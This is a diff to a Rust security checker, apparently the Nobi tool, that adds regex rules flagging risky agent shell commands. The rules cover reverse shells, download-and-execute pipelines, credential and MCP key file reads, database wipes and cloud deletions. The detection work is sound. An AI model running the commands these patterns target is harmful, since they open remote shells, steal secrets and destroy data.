@@ -26,6 +26,7 @@ use serde_json::Value;
 
 use crate::i18n;
 
+mod reach;
 #[cfg(test)]
 mod regression;
 mod shell;
@@ -331,6 +332,26 @@ const L_HIDDEN: Label = (
 const L_UNHOOK: Label =
     ("Nobi'nin hook'larını kaldırıyor (ajanlar ona sormayı bırakır)", "Removes Nobi's hooks (agents stop asking it)");
 const L_INSTALL_SCRIPT: Label = ("Kurulumda otomatik çalışan betik ekliyor", "Adds a script that runs on install");
+const L_REVERSE_SHELL: Label = (
+    "Bu bilgisayarın kabuğunu uzaktaki birine açıyor (ters kabuk)",
+    "Hands this computer's shell to someone elsewhere (reverse shell)",
+);
+const L_DB_DESTROY: Label = ("Veritabanında veri siliyor", "Deletes data in a database");
+const L_DB_REWRITE: Label =
+    ("Bir tablonun bütün satırlarını değiştiriyor (WHERE yok)", "Changes every row of a table (no WHERE)");
+const L_WITHDRAW: Label =
+    ("Yayınlanmış bir paketi veya sürümü geri çekiyor", "Withdraws a published package or release");
+const L_ACCESS: Label = (
+    "Kalıcı erişim veriyor (kullanıcı, yönetici hakkı, anahtar)",
+    "Gives lasting access (a user, administrator rights, a key)",
+);
+const L_API_DELETE: Label = ("Bir web servisine silme isteği gönderiyor", "Asks a web service to delete something");
+const L_GH_API_DELETE: Label = ("GitHub API ile silme", "Deletes through the GitHub API");
+const L_EXFIL: Label = ("Dışarıya veri gönderiyor", "Sends data out");
+const L_AGENT_KEYS: Label = (
+    "Bir ajanın ayar dosyasına erişiyor (MCP anahtarları içerebilir)",
+    "Accesses an agent's settings file (may hold MCP keys)",
+);
 const L_FAKE_INPUT: Label = (
     "Başka pencerelere sahte tıklama veya tuş gönderebilir (Nobi'ye tıklayabilir, terminale yazabilir)",
     "Can send fake clicks or keystrokes to other windows (could click Nobi or type into the terminal)",
@@ -442,8 +463,15 @@ const WRITE_VERBS: &str = r"(>|\btee\b|set-content|out-file|add-content|\bcp\b|\
 /// Interpreters that a downloaded or decoded script is fed to.
 const SHELL_NAMES: &str = "sh|bash|zsh|dash|ksh|mksh|ash|fish";
 
+/// Programs whose output comes from another machine, where one stands first in
+/// a `$( )` that is run: web clients, DNS lookups, `finger`, raw connections.
+const FETCHERS: &str = r"curl|wget|dig|drill|kdig|host|nslookup|finger|nc|ncat|gh\s+(?:api|gist)";
+
 /// `git` and its options before the subcommand: `git -C repo clean -fd`.
 const GIT: &str = r"\bgit(\s+(-[Cc]\s*\S+|--(git-dir|work-tree|namespace)(=|\s+)\S+|--no-pager|-P|--bare))*\s+";
+
+/// A branch others build on, as the last thing a word of a push names.
+const SHARED_BRANCH: &str = r#"["']?(refs/heads/)?(main|master|trunk|develop|development|production|prod|staging|stable|release)["']?(\s|$|[;&|)])"#;
 
 /// A listing that recurses (`-Recurse` or any start of it, its alias `-s`,
 /// `-Depth`) piped into PowerShell's Remove-Item by any of its names — perhaps
@@ -463,6 +491,17 @@ const CONTAINER_RUN: &str = r"\b((docker|podman|nerdctl)(\.exe)?(\s+-[^\s=]+(=\S
 /// on Windows (`C:\`, Git Bash's `/c/`, WSL's `/mnt/c/`) the drive's `Users`
 /// and `Windows` and a home folder in `Users`.
 const HOST_DIR: &str = r#"(/|/(bin|boot|dev|etc|home|lib|lib64|opt|proc|root|sbin|srv|sys|usr|var|users|system|library|applications|private)/?|/(home|users)/[^/\s:"',]+/?|~/?|\$\{?home\}?/?|(%userprofile%|\$\{?env:userprofile\}?)[\\/]?|([a-z]:|//?[a-z]|/mnt/[a-z])([\\/](users|windows)([\\/][^\\/\s:"',]+)?)?[\\/]?)"#;
+
+/// Hosting and database platforms whose own command line deletes what they host.
+const PLATFORMS: &str = "railway|flyctl|fly|netlify|ntl|wrangler|firebase|supabase|neonctl|neon|pscale|turso|vercel|heroku|doctl|hcloud|eksctl|scw|linode-cli|vultr-cli|oci|nomad|dokku|convex|upstash|atlas|confluent|civo|koyeb|eb|cf|ibmcloud";
+
+/// What database tools and web frameworks call emptying a database: the
+/// command itself says it, whatever the database.
+const DB_RESETS: &str = r"\bmysqladmin\b[^\n;&|]*\sdrop\s|\bpg_restore\b[^\n;&|]*\s(--clean|-c)(\s|$)|\bmongorestore\b[^\n;&|]*\s--drop\b|\bartisan\s+(-\S+\s+)*(migrate:(fresh|reset|refresh)|db:wipe)\b|\b(manage\.py|django-admin)\s+(flush|reset_db)\b|\b(rails|rake)\s+(-\S+\s+)*db:(drop|reset|purge|migrate:reset|truncate_all)\b|\b(rails\s+(runner|r)|rake)\s[^\n]*\b(delete_all|destroy_all)\b|\btinker\b[^\n]*(::truncate\s*\(|->delete\s*\(\s*\))|\b(alembic|flask\s+db)\b[^\n;&|]*\sdowngrade\s+base\b|\bknex(@\S+)?\s[^\n;&|]*\bmigrate:rollback\b[^\n;&|]*\s--all\b|\bsequelize(-cli)?(@\S+)?\s+(-\S+\s+)*db:(drop|migrate:undo:all)\b|\btypeorm[\w-]*\b[^\n;&|]*\sschema:drop\b|\bmikro-orm\b[^\n;&|]*\s(schema|migration):(drop|fresh)\b|\bdrizzle-kit(@\S+)?\s+push\b[^\n;&|]*\s--force\b|\bsupabase(@\S+)?\s+(-\S+\s+)*db\s+reset\b|\bsupabase(@\S+)?\s+stop\b[^\n;&|]*\s--no-backup\b|\bmix\s+ecto\.(drop|reset)\b|\bdotnet[\s-]ef\s+database\s+drop\b|\bwp\s+(-\S+\s+)*(db\s+(reset|clean|drop)|site\s+empty)\b|\bdoctrine:(database|schema):drop\b[^\n;&|]*\s--force\b|\bflyway\b[^\n;&|]*\sclean\b|\bliquibase\b[^\n;&|]*\sdrop-?all\b|\bdbmate\b[^\n;&|]*\sdrop\b|\batlas\s+schema\s+clean\b|\bconvex(@\S+)?\s+import\b[^\n;&|]*\s--replace(-all)?\b|\betcdctl\b[^\n;&|]*\sdel\b[^\n;&|]*\s--(prefix|from-key)\b|\bprisma@\S+\s+migrate\s+reset\b";
+
+/// Files where agents keep their MCP servers with the servers' keys, and
+/// Claude Code its account: what the npm worms of 2026 collected.
+const AGENT_KEYS: &str = r"(^|[\s'\x22=:/\\~(])\.claude\.json\b|\.claude[\\/]+mcp\.json\b|\.kiro[\\/]+settings[\\/]+mcp\.json\b|\.cursor[\\/]+mcp\.json\b|\bmcp_config\.json\b|\bclaude_desktop_config\.json\b";
 
 static COMMAND_RULES: LazyLock<Vec<Rule>> = LazyLock::new(|| {
     let recursive_rm = r"(\brm\s+(-{1,2}[\w=-]*\s+)*-[a-z]*r[a-z]*\b|\brm\s+[^\n]*--recursive|\b(remove-item|ri|rmdir|rd|del|erase)\b[^\n]*\s-r(e(c(u(r(s(e)?)?)?)?)?)?\b|\b(rmdir|rd)\s+[^\n]*/s\b|\bdel\s+[^\n]*/s\b)";
@@ -499,16 +538,32 @@ static COMMAND_RULES: LazyLock<Vec<Rule>> = LazyLock::new(|| {
             // between stages keeps `||` from counting as a pipe.) The shell may
             // come by path or through `sudo`/`env`. Python, Node, Perl and Ruby
             // are read by `shell::piped`: `| python3 -m json.tool` only reads.
+            // After `iex` a quote may close — `powershell -c "irm … | iex"`,
+            // `Start-Process … -ArgumentList '… | iex'`; what a quote holds for a
+            // POSIX shell is read as commands. And a page is not the only thing
+            // that holds a script: a DNS record does as well.
             &format!(
-                r"\b(curl|wget|iwr|irm|invoke-webrequest|invoke-restmethod)\b[^|\n]*(\|[^|\n]+)*\|\s*((sudo|doas|run0)\s+((-\S+|\w+=\S*)\s+)*)?([^\s|;&]*[\\/])?(env\s+((-\S+|\w+=\S*)\s+)*)?({SHELL_NAMES}|source|\.|iex|invoke-expression|pwsh|powershell|cmd|osascript)(\.exe)?(\s|$|[;&|)])"
+                r#"\b(curl|wget|iwr|irm|invoke-webrequest|invoke-restmethod|downloadstring|downloaddata|dig|nslookup|resolve-dnsname|finger)\b[^|\n]*(\|[^|\n]+)*\|\s*((sudo|doas|run0)\s+((-\S+|\w+=\S*)\s+)*)?([^\s|;&]*[\\/])?(env\s+((-\S+|\w+=\S*)\s+)*)?(({SHELL_NAMES}|source|\.|iex|invoke-expression|pwsh|powershell|cmd|osascript)(\.exe)?(\s|$|[;&|)])|(iex|invoke-expression)["'`}}\]])"#
             ),
+        )
+        .unless_mentioned(),
+        rule(
+            "download_exec",
+            Critical,
+            L_DOWNLOAD_EXEC,
+            Tag::None,
+            // `iex (irm …)`, a script block made of it, and each line of it run
+            // by itself: `irm … | % { iex $_ }`.
+            r"\b(iex|invoke-expression)\b[^\n]*(downloadstring|downloaddata|\biwr\b|\birm\b|invoke-webrequest|invoke-restmethod|resolve-dnsname|\bnslookup\b)|\[scriptblock\]::create\([^\n]*(downloadstring|downloaddata|\biwr\b|\birm\b|invoke-webrequest|invoke-restmethod|resolve-dnsname|\bnslookup\b)|\b(iwr|irm|invoke-webrequest|invoke-restmethod|downloadstring|resolve-dnsname|nslookup)\b[^\n]*\|\s*(%|foreach-object|foreach)\s*(-process\s*)?\{[^}\n]*\b(iex|invoke-expression)\b",
         ),
         rule(
             "download_exec",
             Critical,
             L_DOWNLOAD_EXEC,
             Tag::None,
-            r"\b(iex|invoke-expression)\b[^\n]*(downloadstring|\biwr\b|\birm\b|invoke-webrequest|invoke-restmethod)|\[scriptblock\]::create\([^\n]*(downloadstring|\biwr\b|\birm\b|invoke-webrequest|invoke-restmethod)",
+            // cmd runs each line a program prints: `for /f %i in ('curl …') do
+            // %i`. `do set IP=%i` and `do @echo %i` only keep or show it.
+            r#"\bfor\s+/f\b[^\n]*?\bin\s*\(\s*["'`][^\n]*?\b(curl|nslookup|finger|certutil|bitsadmin|iwr|irm|invoke-webrequest|invoke-restmethod|resolve-dnsname)\b[^\n]*?\)\s*do\s+@?(call\s+|start\s+("[^"\n]*"\s+)?(/\w+\s+)*|cmd(\.exe)?\s+/[ckr]\s+)?["']?%"#,
         ),
         rule(
             "download_exec",
@@ -520,7 +575,7 @@ static COMMAND_RULES: LazyLock<Vec<Rule>> = LazyLock::new(|| {
             // `eval "$(curl …)"`, `bash <(curl …)`,
             // `source <(curl …)`, `bash <<< "$(curl …)"`.
             &format!(
-                r#"\b({SHELL_NAMES}|python[\d.]*|node|perl|ruby|php|pwsh|powershell|osascript)(\.exe)?\b[^\n]*?\s-[\w-]*[ce]\w*(\s+[^\s"'$`]+)*?\s+["']?(\$\(|`)\s*((sudo|env)\s+)?(curl|wget|iwr|irm|invoke-webrequest|invoke-restmethod)\b|\beval\s+["']?(\$\(|`)\s*((sudo|env)\s+)?(curl|wget|iwr|irm)\b|(^|[\s;&|(`])({SHELL_NAMES}|source|\.|python[\d.]*|node|perl|ruby|php)(\s+-\S+)*\s+(<\s*)?<\(\s*((sudo|env)\s+)?(curl|wget)\b|\b({SHELL_NAMES}|python[\d.]*|node|perl|ruby|php)(\s+-\S+)*\s+<<<\s*["']?(\$\(|`)\s*(curl|wget)\b"#
+                r#"\b({SHELL_NAMES}|python[\d.]*|node|perl|ruby|php|pwsh|powershell|osascript)(\.exe)?\b[^\n]*?\s-[\w-]*[ce]\w*(\s+[^\s"'$`]+)*?\s+["']?(\$\(|`)\s*((sudo|env)\s+)?({FETCHERS}|iwr|irm|invoke-webrequest|invoke-restmethod)\b|\beval\s+["']?(\$\(|`)\s*((sudo|env)\s+)?({FETCHERS}|iwr|irm)\b|(^|[\s;&|(`])({SHELL_NAMES}|source|\.|python[\d.]*|node|perl|ruby|php)(\s+-\S+)*\s+(<\s*)?<\(\s*((sudo|env)\s+)?({FETCHERS})\b|\b({SHELL_NAMES}|python[\d.]*|node|perl|ruby|php)(\s+-\S+)*\s+<<<\s*["']?(\$\(|`)\s*({FETCHERS})\b"#
             ),
         ),
         rule(
@@ -542,6 +597,19 @@ static COMMAND_RULES: LazyLock<Vec<Rule>> = LazyLock::new(|| {
                 r#"(powershell|pwsh)(\.exe)?\b[^\n]*\s[-/]e(c|n(c(o(d(e(d(c(o(m(m(a(n(d)?)?)?)?)?)?)?)?)?)?)?)?)?\s+["']?[a-z0-9+/=]{{16,}}|\bbase64\s+(-\w+\s+)*(-\w*d\w*|--decode)\b[^|\n]*\|\s*((sudo|doas)\s+(-\S+\s+)*)?([^\s|;&]*[\\/])?(env\s+)?({SHELL_NAMES}|pwsh|powershell|iex)(\.exe)?(\s|$|[;&|)])|frombase64string[^\n]*(iex|invoke-expression)|\b(iex|invoke-expression)\b[^\n]*frombase64string|\b({SHELL_NAMES}|python[\d.]*|node|perl|ruby|php)(\s+-\S+)*\s+<<<\s*["']?(\$\(|`)[^\n]*\b(base64\s+(-\w+\s+)*(-\w*d\w*|--decode)|openssl\s+(base64|enc)\b[^\n]*\s-d|xxd\s+(-\w+\s+)*-\w*r)|(\bos\.(system|popen)|\bsubprocess\.\w+|\bexec|\beval|\bexecsync|\bspawnsync)\s*\(\s*[^\n]{{0,40}}?(b64decode|base64\.(b64)?decode|buffer\.from|\batob|frombase64string)\b|\b(eval|({SHELL_NAMES}|python[\d.]*|node|perl|ruby|php)(\.exe)?\s+(-\S+\s+)*-[a-z]*[ce])\s+["']?(\$\(|`)[^\n]*\b(base64\s+(-\w+\s+)*(-\w*d\w*|--decode)|openssl\s+(base64|enc)\b[^\n]*\s-d|xxd\s+(-\w+\s+)*-\w*r)\b|\b(openssl\s+(base64|enc)\b[^|\n]*\s-d\b|xxd\s+(-\w+\s+)*-\w*r\w*)[^|\n]*\|\s*(sudo\s+)?([^\s|;&]*[\\/])?({SHELL_NAMES})(\s|$|[;&|)])"#
             ),
         ),
+        // A shell tied to a connection: the reading (`reach`) sees the programs
+        // and the code that do it. These see bash's own network files with a
+        // shell in front, a descriptor opened on one and then read by a shell or
+        // run word by word, PowerShell's TCP client, netcat handed a shell
+        // wherever it runs (`docker exec web nc -e sh …`), and zsh's `ztcp`.
+        rule(
+            "reverse_shell",
+            Critical,
+            L_REVERSE_SHELL,
+            Tag::None,
+            r#"\b(ba|z|da|k|mk|a|fi)?sh(\s+-\w+)*\s+\d*(>&|&>|<>|<|>)\s*["']?/dev/(tcp|udp)/[^\s"'`;|&()<>]*|(?s:\bexec\s+(\d+|\{\w+\})?\s*(<>|<|>)\s*["']?/dev/(tcp|udp)/.*?(\b(ba|z|da|k|mk|a|fi)?sh\b[^\n;|&]*[<>]&\s*["']?\$?\{?\w|([;&|{(\n]|\bdo\b|\bthen\b)\s*\$\{?\w+\}?\s+\d*[<>]&|\|\s*(ba|z|da|k|a)?sh\b|\beval\b))|(?s:\bnet\.sockets\.(tcpclient|socket)\b.*?(\bgetstream\b|\.receive\b).*?(\biex\b|\binvoke-expression\b|\bcmd(\.exe)?\b|\bpowershell\b|\bdiagnostics\.process\b))|\b(nc|ncat|netcat)(\.\w+)?\b[^\n;&|]*\s(-\w*[ec]\s*|--(sh-)?exec(\s+|=))["']?(/\w+)*/?(ba|z|da|k|a)?sh\b|(?s:\bztcp\s.*?\b(ba|z|da|k|a)?sh\b[^\n;&|]*[<>]&)"#,
+        )
+        .unless_mentioned(),
         rule(
             "security_tamper",
             Critical,
@@ -556,6 +624,14 @@ static COMMAND_RULES: LazyLock<Vec<Rule>> = LazyLock::new(|| {
             ("Diski biçimlendiriyor veya üzerine yazıyor", "Formats or overwrites a disk"),
             Tag::None,
             r"\bmkfs(\.\w+)?\b|\bdd\s+[^\n]*of=/dev/(sd|nvme|hd|r?disk|mmcblk)|\bformat(\.com)?\s+[a-z]:|\bdiskpart\b|clear-disk|format-volume|initialize-disk|remove-partition|>\s*/dev/sd[a-z]|\bdiskutil\s+(erase\w*|zerodisk|secureerase|partitiondisk|reformat|apfs\s+(delete\w*|erase\w*))\b",
+        )
+        .unless_mentioned(),
+        rule(
+            "disk_wipe",
+            Critical,
+            ("Bir WSL dağıtımını içindeki bütün dosyalarla siliyor", "Deletes a WSL distribution and every file in it"),
+            Tag::None,
+            r"\bwsl(\.exe)?\s+(-\S+\s+)*--unregister\s+\S+",
         )
         .unless_mentioned(),
         rule(
@@ -641,6 +717,19 @@ static COMMAND_RULES: LazyLock<Vec<Rule>> = LazyLock::new(|| {
             ),
         )
         .unless_mentioned(),
+        // `--mirror` and `--prune` delete what the local repository lacks; a
+        // branch everyone works on is named. Any other branch is a cleanup
+        // after a merge, and stays a push.
+        rule(
+            "force_push",
+            High,
+            ("Uzak depodaki dalları siliyor", "Deletes branches on the remote"),
+            Tag::None,
+            &format!(
+                r#"{GIT}push\b[^\n;&|]*\s(--mirror|--prune)(\s|$|[;&|"'])|{GIT}push\b[^\n;&|]*\s(--delete|-d)\s+([^\s;&|]+\s+)*{SHARED_BRANCH}|{GIT}push\b[^\n;&|]*\s["']?:{SHARED_BRANCH}"#
+            ),
+        )
+        .unless_mentioned(),
         rule(
             "git_destructive",
             High,
@@ -720,8 +809,23 @@ static COMMAND_RULES: LazyLock<Vec<Rule>> = LazyLock::new(|| {
             High,
             ("Şüpheli Windows aracı (LOLBin)", "Suspicious built-in Windows tool (LOLBin)"),
             Tag::None,
-            r"\bmshta\b|\bregsvr32\b[^\n]*(/i:|scrobj)|\brundll32\b[^\n]*(javascript:|https?:)|\bcertutil\b[^\n]*(-urlcache|-decode)|\bbitsadmin\b[^\n]*/transfer|\bwmic\b[^\n]*process\s+call\s+create|\bmsiexec\b[^\n]*/i\s+https?:|\binstallutil\b|\bcmstp\b|\bforfiles\b[^\n]*/c",
+            // msiexec takes a web address with any of its switches (`/i`,
+            // `/package`, `/a`, `/j`), quoted or not.
+            r#"\bmshta\b|\bregsvr32\b[^\n]*(/i:|scrobj)|\brundll32\b[^\n]*(javascript:|https?:)|\bcertutil\b[^\n]*(-urlcache|-decode)|\bbitsadmin\b[^\n]*/transfer|\bwmic\b[^\n]*process\s+call\s+create|\bmsiexec\b[^\n]*[\s"'=]https?:|\binstallutil\b|\bcmstp\b|\bforfiles\b[^\n]*/c"#,
         ),
+        // `\\host@SSL\DavWWWRoot\x.exe` is a file on the web that Windows opens
+        // as if it lay on a network drive: no download, no mark of the web.
+        rule(
+            "lolbin",
+            High,
+            (
+                "İnternetteki bir klasörü ağ sürücüsü gibi açıyor (WebDAV)",
+                "Opens a folder on the internet as a network drive (WebDAV)",
+            ),
+            Tag::None,
+            r#"\\{2,4}[\w.-]+@(ssl|\d{2,5})(@\d+)?\\|\\{1,2}davwwwroot\\"#,
+        )
+        .unless_mentioned(),
         rule(
             "exec_policy",
             High,
@@ -735,9 +839,17 @@ static COMMAND_RULES: LazyLock<Vec<Rule>> = LazyLock::new(|| {
             ("Gizli bilgi / kimlik dosyasına erişiyor", "Accesses secrets or credential files"),
             Tag::Secret,
             // `.env.example` and its kin hold placeholders, not secrets.
-            r#"((^|[\s'"=:/\\~(])\.(ssh|gnupg|azure|password-store)([\s'"\\/;&|)<>,]|$)|(^|[\s'"=:/\\~(])\.(aws|kube)([\s'";&|)<>,]|[\\/]?($|[\s'";&|)<>,]))|\bid_(rsa|dsa|ecdsa|ed25519)\b|\.aws[\\/]credentials|\.config[\\/]gcloud|\.kube[\\/]config|\.docker[\\/]config\.json|\.git-credentials|\.netrc\b|\.npmrc\b|\.pypirc\b|\.pgpass\b|(^|[\s\\/'"=@])\.env(\.[\w-]+)?\b|credentials\.json|\bsecrets?\.(json|ya?ml|toml)\b|\bcmdkey\b|\bvaultcmd\b|get-storedcredential|\bmimikatz\b|\blsass\b|reg(\.exe)?\s+save\s+hklm\\(sam|security|system)|login(\\?\s|%20| )data|web(\\?\s|%20| )data|network[\\/]cookies|\.codex[\\/]auth\.json|\bgh[\\/]hosts\.ya?ml|github cli[\\/]hosts\.ya?ml|(\.mozilla|mozilla|firefox|thunderbird|librewolf)[\\/][^\n]*(logins(-backup)?\.json|key[34]\.db|signons\.sqlite)|cookies\.sqlite|wallet\.dat|\bsecurity\s+(find-(generic|internet)-password|dump-keychain|export)\b|library[\\/]+keychains[\\/]|library[\\/]+cookies[\\/])"#,
+            r#"((^|[\s'"=:/\\~(])\.(ssh|gnupg|azure|password-store)([\s'"\\/;&|)<>,]|$)|(^|[\s'"=:/\\~(])\.(aws|kube)([\s'";&|)<>,]|[\\/]?($|[\s'";&|)<>,]))|\bid_(rsa|dsa|ecdsa|ed25519)\b|\.aws[\\/]credentials|\.config[\\/]gcloud|\.kube[\\/]config|\.docker[\\/]config\.json|\.git-credentials|\.netrc\b|\.npmrc\b|\.pypirc\b|\.pgpass\b|(^|[\s\\/'"=@])\.env(\.[\w-]+)?\b|credentials\.json|\bsecrets?\.(json|ya?ml|toml)\b|\bcmdkey\b|\bvaultcmd\b|get-storedcredential|\bmimikatz\b|\blsass\b|reg(\.exe)?\s+save\s+hklm\\(sam|security|system)|login(\\?\s|%20| )data|web(\\?\s|%20| )data|network[\\/]cookies|\.codex[\\/]auth\.json|\bgh[\\/]hosts\.ya?ml|github cli[\\/]hosts\.ya?ml|(\.mozilla|mozilla|firefox|thunderbird|librewolf)[\\/][^\n]*(logins(-backup)?\.json|key[34]\.db|signons\.sqlite)|cookies\.sqlite|wallet\.dat|\bsecurity\s+(find-(generic|internet)-password|dump-keychain|export)\b|library[\\/]+keychains[\\/]|library[\\/]+cookies[\\/]|\bcredentials\.tfrc\.json\b|\.cargo[\\/]+credentials\b|\.vault-token\b|\b_authtoken\b|kubernetes\.io[\\/]+serviceaccount[\\/]+token\b|\biam/security-credentials\b|/service-accounts/[^/\s]+/(token|identity)\b|/metadata/identity/oauth2/token\b)"#,
         )
         .except(names_a_template),
+        // The keys of the MCP servers an agent talks to stand in its settings.
+        rule(
+            "secrets",
+            Medium,
+            L_AGENT_KEYS,
+            Tag::Secret,
+            AGENT_KEYS,
+        ),
         rule(
             "exfil_known",
             High,
@@ -767,9 +879,23 @@ static COMMAND_RULES: LazyLock<Vec<Rule>> = LazyLock::new(|| {
         rule(
             "db_destroy",
             High,
-            ("Veritabanında veri siliyor", "Deletes data in a database"),
+            L_DB_DESTROY,
             Tag::None,
             r#"\bdrop\s+(table|database|schema|collection)\b|\btruncate\s+table\b|\bdelete\s+from\s+[\w."`\[\]]+\s*(;|"|'|$)|\bflushall\b|\bflushdb\b|prisma\s+migrate\s+reset|--force-reset|rails\s+db:(drop|reset)|--accept-data-loss"#,
+        )
+        .unless_mentioned(),
+        // The commands database tools and web frameworks have for it. What the
+        // SQL itself says is read by `reach::empties_database`.
+        rule("db_destroy", High, L_DB_DESTROY, Tag::None, DB_RESETS).unless_mentioned().except(only_looks),
+        rule(
+            "db_destroy",
+            Medium,
+            (
+                "Adına bakılırsa veritabanını sıfırlayan bir betik",
+                "By its name, a script that resets the database",
+            ),
+            Tag::None,
+            r"\b(npm|pnpm|yarn|bun|make|just|task|composer)\s+(-\S+\s+)*(run(-script)?\s+)?([\w.-]+[:_-])?((db|database)[:_-](reset|drop|wipe|nuke|fresh|purge|destroy)|(reset|drop|wipe|nuke|purge|destroy)[:_-](db|database))\b",
         )
         .unless_mentioned(),
         rule(
@@ -784,8 +910,18 @@ static COMMAND_RULES: LazyLock<Vec<Rule>> = LazyLock::new(|| {
             // process or user namespace; capabilities that undo the
             // confinement; raw disks and memory; security profiles switched off.
             &format!(
-                r#"{CONTAINER_RUN}[^\n;&|]*?(\s--privileged(=(true|t|1))?(\s|$|["'])|\s(-v|--volume)(\s+|=)?["']?{HOST_DIR}["']?:|\s--mount(\s+|=)["']?[^\s"']*\b(source|src)=["']?{HOST_DIR}["']?(,|\s|$)|(docker|podman)\.sock|docker_engine|\s--(pid|userns)(\s+|=)["']?host\b|\s--cap-add(\s+|=)["']?\S*?\b(cap_)?(all|sys_admin|sys_module|sys_ptrace|sys_rawio|sys_boot|dac_read_search)\b|\s--security-opt(\s+|=)["']?\S*(unconfined|label[=:]disable)|\s--device(\s+|=)["']?/dev/(sd|nvme|hd|xvd|vd|mmcblk|r?disk|mem|kmem|port|mapper/|dm-))|\b(docker|podman|nerdctl)\s+system\s+prune\b[^\n]*\s-a|\b(docker|podman|nerdctl)\s+volume\s+(rm|prune)"#
+                r#"{CONTAINER_RUN}[^\n;&|]*?(\s--privileged(=(true|t|1))?(\s|$|["'])|\s(-v|--volume)(\s+|=)?["']?{HOST_DIR}["']?:|\s--mount(\s+|=)["']?[^\s"']*\b(source|src)=["']?{HOST_DIR}["']?(,|\s|$)|(docker|podman)\.sock|docker_engine|\s--(pid|userns)(\s+|=)["']?host\b|\s--cap-add(\s+|=)["']?\S*?\b(cap_)?(all|sys_admin|sys_module|sys_ptrace|sys_rawio|sys_boot|dac_read_search)\b|\s--security-opt(\s+|=)["']?\S*(unconfined|label[=:]disable)|\s--device(\s+|=)["']?/dev/(sd|nvme|hd|xvd|vd|mmcblk|r?disk|mem|kmem|port|mapper/|dm-))|\b(docker|podman|nerdctl)\s+system\s+prune\b[^\n]*\s-a|\b(docker|podman|nerdctl)\s+volume\s+(rm|remove|prune)"#
             ),
+        )
+        .unless_mentioned(),
+        // `compose down` keeps the volumes, where a project's database lives;
+        // `-v` does not.
+        rule(
+            "docker",
+            High,
+            ("Docker birimlerini içindeki verilerle siliyor", "Deletes Docker volumes and the data in them"),
+            Tag::None,
+            r"\b((docker|podman|nerdctl)\s+compose|docker-compose|podman-compose)\b[^\n;&|]*\sdown\b[^\n;&|]*\s(-v|--volumes)(\s|$|[;&|)\x22'])",
         )
         .unless_mentioned(),
         rule(
@@ -796,10 +932,45 @@ static COMMAND_RULES: LazyLock<Vec<Rule>> = LazyLock::new(|| {
             r"terraform\s+(destroy|apply\b[^\n]*-auto-approve)|kubectl\s+delete|aws\s+s3\s+(rm|rb)\b|aws\s+[^\n]*\s(delete|terminate)-|\baz\s+[^\n]*\sdelete\b|gcloud\s+[^\n]*\sdelete\b|vercel\s+(rm|remove)\b|heroku\s+(apps:destroy|pg:reset)",
         )
         .unless_mentioned(),
+        // The same through the tools that describe infrastructure as code…
+        rule(
+            "cloud_delete",
+            High,
+            ("Bulutta kaynak siliyor", "Deletes cloud resources"),
+            Tag::None,
+            r"\b(terraform|tofu|terragrunt)(\s+(-\S+|run|run-all|stack))*\s+(destroy\b|apply\b[^\n;&|]*\s-{1,2}(auto-approve|destroy)\b|workspace\s+delete\b)|\bpulumi(\s+-\S+)*\s+(destroy|down|stack\s+rm)\b|\b(cdk|cdktf)(@\S+)?(\s+-\S+)*\s+destroy\b|\b(serverless|sls|sst)(@\S+)?(\s+-\S+)*\s+remove\b|\bsam\s+delete\b|\bhelm(\s+-{1,2}[\w-]+(=\S+|\s+[^\s-]\S*)?)*\s+(uninstall|delete|del|un)\s|\bgsutil(\s+-\S+(\s+(\x22[^\x22]*\x22|'[^']*'|[^\s-]\S*))?)*\s+(rm|rb)\s|\bgcloud\s+storage\s+rm\s|\brailway\s+down\b",
+        )
+        .unless_mentioned()
+        .except(only_looks),
+        // …and through a platform's own command line, which has the verb a few
+        // words in: `wrangler r2 bucket delete`, `fly volumes destroy`.
+        rule(
+            "cloud_delete",
+            High,
+            ("Bulutta kaynak siliyor", "Deletes cloud resources"),
+            Tag::None,
+            &format!(
+                r"\b({PLATFORMS})(@[\w.^~-]+)?(\.cmd|\.exe)?(\s+(-{{1,2}}[\w-]+(=\S+)?|[\w:./@-]+)){{0,10}}?\s+([\w-]+:)*(delete|destroy|remove|rm|del|purge|terminate|wipe|drop)(\s|$|[;&|)\x22'])"
+            ),
+        )
+        .unless_mentioned()
+        .except(not_its_verb),
+        rule(
+            "cloud_delete",
+            Medium,
+            (
+                "Hedefte olup kaynakta olmayan dosyaları da siliyor",
+                "Also deletes files the source doesn't have",
+            ),
+            Tag::None,
+            r"\baws\s+s3\s+sync\b[^\n;&|]*\s--delete\b|\bgsutil\b[^\n;&|]*\srsync\b[^\n;&|]*\s-\w*d\w*\b|\bgcloud\s+storage\s+rsync\b[^\n;&|]*\s--delete-unmatched|\brclone\s+(-\S+\s+)*sync\s",
+        )
+        .unless_mentioned()
+        .except(only_looks),
         rule(
             "gh_api_delete",
             High,
-            ("GitHub API ile silme", "Deletes through the GitHub API"),
+            L_GH_API_DELETE,
             Tag::None,
             r"gh\s+api\b[^\n]*(-x|--method)\s*delete",
         ),
@@ -827,16 +998,21 @@ static COMMAND_RULES: LazyLock<Vec<Rule>> = LazyLock::new(|| {
         rule(
             "exfil",
             Medium,
-            ("Dışarıya veri gönderiyor", "Sends data out"),
+            L_EXFIL,
             Tag::Exfil,
             r"\bcurl\b[^\n]*\s(-d|--data(-binary|-raw|-urlencode)?|-F|--form|-T|--upload-file)\s|\bwget\b[^\n]*--post-(data|file)|\b(invoke-webrequest|invoke-restmethod|iwr|irm)\b[^\n]*-(method\s+(post|put)|body|infile)\b|\b(nc|ncat|netcat|socat)\s|\bscp\s|\brsync\b[^\n]*\s\S+:\S*|\b(s?ftp)\s|send-mailmessage",
         ),
+        // bash's own network files, as `nc` is above. Whether a port on this
+        // computer or a container next to it answers is nobody else's business.
+        rule("exfil", Medium, L_EXFIL, Tag::Exfil, r#"[<>&]\s*["']?/dev/(tcp|udp)/["']?[^/\s"';&|)]+"#)
+            .unless_mentioned()
+            .except(asks_a_neighbour),
         rule(
             "env_dump",
             Medium,
             ("Ortam değişkenlerini döküyor (token içerebilir)", "Dumps environment variables (may include tokens)"),
             Tag::Secret,
-            r"(^|[\s;&|])(env|printenv)\s*($|[|>;&])|get-childitem\s+env:|\bgci\s+env:|\bls\s+env:|\bdir\s+env:",
+            r"(^|[\s;&|])(env|printenv)\s*($|[|>;&])|(\$\(|`)\s*(env|printenv)\s*($|[|>;&)`])|get-childitem\s+env:|\bgci\s+env:|\bls\s+env:|\bdir\s+env:|/proc/[^/\s]+/environ\b",
         ),
         rule(
             "registry",
@@ -923,7 +1099,17 @@ struct Detector {
     category: &'static str,
     level: Level,
     label: Label,
+    tag: Tag,
     find: fn(&[shell::Pipeline]) -> Option<String>,
+}
+
+const fn detector(
+    category: &'static str,
+    level: Level,
+    label: Label,
